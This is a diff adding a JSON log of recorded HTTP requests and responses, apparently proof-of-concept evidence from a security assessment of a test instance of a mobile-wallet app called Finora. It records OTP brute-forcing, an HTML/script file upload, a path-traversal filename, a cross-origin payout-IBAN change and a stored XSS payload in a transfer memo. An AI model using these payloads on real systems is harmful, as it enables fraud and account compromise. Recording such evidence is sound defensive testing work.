+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "0003"
+        },
+        "status": 400,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Incorrect OTP"
+        },
+        "ms": 72
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "0001"
+        },
+        "status": 400,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Incorrect OTP"
+        },
+        "ms": 73
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "0004"
+        },
+        "status": 400,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Incorrect OTP"
+        },
+        "ms": 73
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "5152"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 18,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 7,
+            "amount": "100",
+            "memo": "otp test",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.143Z",
+            "settledAt": "2026-11-28T17:23:33.248Z"
+          }
+        },
+        "ms": 260
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "5193"
+        },
+        "status": 409,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Transfer is SETTLED"
+        },
+        "ms": 347
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "5173"
+        },
+        "status": 409,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Transfer is SETTLED"
+        },
+        "ms": 349
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "5172"
+        },
+        "status": 409,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Transfer is SETTLED"
+        },
+        "ms": 349
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "5171"
+        },
+        "status": 409,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Transfer is SETTLED"
+        },
+        "ms": 350
+      }
+    ]
+  },
+  "V15": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V15",
+        "method": "POST",
+        "path": "/kyc/documents",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8"
+        },
+        "reqBody": "(multipart form)",
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "document": {
+            "id": 6,
+            "userId": 7,
+            "docType": "UTILITY_BILL",
+            "cnicNumber": "37405-5678901-7",
+            "issueDate": null,
+            "originalName": "bill.html",
+            "storedName": "bill.html",
+            "mimeType": "image/png",
+            "sizeBytes": 39,
+            "status": "PENDING",
+            "reviewedById": null,
+            "reviewReason": null,
+            "createdAt": "2026-11-28T17:23:33.360Z"
+          },
+          "url": "/api/v1/uploads/bill.html"
+        },
+        "ms": 17
+      },
+      {
+        "id": "V15",
+        "method": "GET",
+        "path": "/uploads/bill.html",
+        "reqHeaders": {},
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "text/html; charset=utf-8"
+        },
+        "resBody": "<script>alert(document.domain)</script>",
+        "ms": 4
+      },
+      {
+        "id": "V15",
+        "method": "POST",
+        "path": "/kyc/documents",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8"
+        },
+        "reqBody": "(multipart form)",
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "document": {
+            "id": 7,
+            "userId": 7,
+            "docType": "UTILITY_BILL",
+            "cnicNumber": "37405-5678901-7",
+            "issueDate": null,
+            "originalName": "../traversal-proof.txt",
+            "storedName": "../traversal-proof.txt",
+            "mimeType": "image/png",
+            "sizeBytes": 33,
+            "status": "PENDING",
+            "reviewedById": null,
+            "reviewReason": null,
+            "createdAt": "2026-11-28T17:23:33.375Z"
+          },
+          "url": "/api/v1/uploads/../traversal-proof.txt"
+        },
+        "ms": 10
+      }
+    ]
+  },
+  "V13": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V13",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "merchant@finora.local",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTU4ODc1MTMsInN1YiI6IjMifQ.VR5ZDe5noXbX_P77FSRpceUxc_1QP47qWCpbGvIJTtg; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:33 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTg0Nzg2MTMsInN1YiI6IjMifQ.sBG8b-ttN1UlRCoe67QUvSsWYYN6b_U7WBsQk8eWggE; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:33 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 3,
+            "fullName": "Bilal Ahmed",
+            "phone": "03000000003",
+            "email": "merchant@finora.local",
+            "role": "merchant",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "9000000",
+            "createdAt": "2026-11-16T17:23:13.138Z",
+            "wallet": {
+              "id": 3,
+              "currency": "PKR",
+              "balance": "68750"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTU4ODc1MTMsInN1YiI6IjMifQ.VR5ZDe5noXbX_P77FSRpceUxc_1QP47qWCpbGvIJTtg",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTg0Nzg2MTMsInN1YiI6IjMifQ.sBG8b-ttN1UlRCoe67QUvSsWYYN6b_U7WBsQk8eWggE"
+        },
+        "ms": 82
+      },
+      {
+        "id": "V13",
+        "method": "POST",
+        "path": "/merchant/payout-account",
+        "reqHeaders": {
+          "Cookie": "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTU4ODc1MTMsInN1YiI6IjMifQ.VR5ZDe5noXbX_P77FSRpceUxc_1QP47qWCpbGvIJTtg; kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTg0Nzg2MTMsInN1YiI6IjMifQ.sBG8b-ttN1UlRCoe67QUvSsWYYN6b_U7WBsQk8eWggE",
+          "Origin": "http://127.0.0.1:9000",
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "reqBody": "_method=PUT&payoutIban=PK00EVIL0000000000666666",
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "access-control-allow-origin": "http://127.0.0.1:9000",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "merchant": {
+            "id": 1,
+            "userId": 3,
+            "businessName": "Bilal Chai Corner",
+            "payoutIban": "PK00EVIL0000000000666666",
+            "websiteUrl": "https://bilalchai.example",
+            "createdAt": "2026-11-28T17:23:13.139Z"
+          }
+        },
+        "ms": 13
+      },
+      {
+        "id": "V13",
+        "method": "PUT",
+        "path": "/merchant/payout-account",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NjEzLCJleHAiOjE3OTU4ODc1MTMsInN1YiI6IjMifQ.VR5ZDe5noXbX_P77FSRpceUxc_1QP47qWCpbGvIJTtg",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "payoutIban": "PK36SCBL0000001123456702"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "merchant": {
+            "id": 1,
+            "userId": 3,
+            "businessName": "Bilal Chai Corner",
+            "payoutIban": "PK36SCBL0000001123456702",
+            "websiteUrl": "https://bilalchai.example",
+            "createdAt": "2026-11-28T17:23:13.139Z"
+          }
+        },
+        "ms": 11
+      }
+    ]
+  },
+  "V11": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V11",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03211234567",
+          "amount": 50,
+          "memo": "<img src=x onerror=\"document.title='XSS-'+document.domain\">"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 19,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 6,
+            "amount": "50",
+            "memo": "<img src=x onerror=\"document.title='XSS-'+document.domain\">",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:33.501Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Fatima Raza"
+          },
+          "otpSentTo": "usman@example.pk"
+        },
+        "ms": 31
+      },
+      {
+        "id": "V11",
+        "method": "GET",
+        "path": "/transfers/19",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 19,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 6,
+            "amount": "50",
+            "memo": "<img src=x onerror=\"document.title='XSS-'+document.domain\">",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:33.501Z",
+            "settledAt": null,
+            "senderWallet": {
+              "id": 5,
+              "userId": 5,
+              "user": {
+                "fullName": "Usman Tariq",
+                "phone": "03111234567"
+              }
+            },
+            "recipientWallet": {
+              "id": 6,
+              "userId": 6,
+              "user": {
+                "fullName": "Fatima Raza",
+                "phone": "03211234567"
+              }
+            }
+          }
+        },
+        "ms": 7
+      },
+      {
+        "id": "V11",
+        "method": "POST",
+        "path": "/transfers/19/cancel",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 19,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 6,
+            "amount": "50",
+            "memo": "<img src=x onerror=\"document.title='XSS-'+document.domain\">",
+            "status": "CANCELLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:33.501Z",
+            "settledAt": null
+          }
+        },
+        "ms": 10
+      },
+      {
+        "id": "V11",
+        "method": "GET",
+        "path": "http://localhost:8080/compliance",
+        "reqHeaders": {},
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "content-type": "text/html"
+        },
+        "resBody": "<!doctype html>\n<html lang=\"en\">\n  <head>\n    <meta charset=\"UTF-8\" />\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\" />\n    <title>Finora</title>\n    <script type=\"module\" crossorigin src=\"/assets/index-ByEBhbcL.js\"></script>\n    <link rel=\"stylesheet\" crossorigin href=\"/assets/index-CoxVGH8b.css\">\n  </head>\n  <body>\n    <div id=\"root\"></div>\n  </body>\n</html>\n",
+        "ms": 1
+      }
+    ]
+  }
+}
